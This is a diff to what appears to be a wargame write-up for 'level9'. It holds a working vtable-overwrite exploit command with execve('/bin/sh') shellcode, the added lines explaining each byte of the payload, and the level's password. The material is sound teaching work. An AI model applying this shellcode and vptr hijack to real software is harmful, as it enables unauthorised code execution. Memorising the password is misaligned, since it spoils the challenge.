@@ -45,6 +45,23 @@ Byte 108-111: 0x0804a00c (New vptr for Object B, pointing back to the start of o
 cmd:
 ./level9 $(python -c 'print "\x10\xa0\x04\x08" + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80" + "A"*81 + "\x0c\xa0\x04\x08"')
 
+Conceptually, the buffer we write looks like:
+
+```text
+[fake vtable pointer] [shellcode] [padding] [overwritten real vptr]
+```
+
+- The overwritten vptr of Object B points back into our buffer (to `0x0804a00c`).
+- At that address we place a single function pointer (`0x0804a010`) which points to our shellcode.
+
+
 passwd:
 f3f0004b6f364cb5a4147e9ef827fa922a4861408845c26b6971ad770d906728
 ```
+
+Here:
+
+- `"\x10\xa0\x04\x08"` is `0x0804a010` (the shellcode entry point).
+- The next bytes are the 23‑byte `execve("/bin/sh")` shellcode.
+- `"A"*81` pads the buffer up to the vptr of Object B.
+- `"\x0c\xa0\x04\x08"` is `0x0804a00c`, which becomes the new vptr pointing into our fake vtable.
